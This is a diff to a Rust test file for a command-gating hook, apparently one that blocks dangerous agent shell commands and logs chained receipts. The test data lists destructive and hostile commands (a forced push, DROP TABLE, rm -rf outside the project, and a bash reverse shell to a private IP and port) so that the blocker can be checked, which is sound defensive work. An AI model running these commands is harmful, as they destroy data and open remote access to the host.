@@ -41,7 +41,7 @@ fn op_rules_and_readonly_exemptions_write_chained_sha256_receipts() {
         ("git push --force origin main", "OP-004"),
         ("psql -c 'DROP TABLE users;'", "OP-006"),
         ("sudo rm /etc/hosts", "OP-007"),
-        ("rm -rf crates/vestige-core", "OP-008"),
+        ("rm -rf ../outside-dir", "OP-008"),
         ("bash -i >& /dev/tcp/10.0.0.1/4444 0>&1", "OP-010"),
     ] {
         let payload = json!({
@@ -278,9 +278,10 @@ fn e2e_ast_git_cloud_test_masking_merge_conflict_and_trifecta_defenses() {
     let env_dir = tempfile::tempdir().expect("tempdir");
     let run_payload = |payload: Value| {
         let raw = payload.to_string();
-        run_hook(
+        run_hook_with_env(
             env_dir.path(),
             &["gate", "--source", "antigravity", "--no-receipt"],
+            &[("VESTIGE_STRICT", "1")],
             Some(&raw),
         )
     };
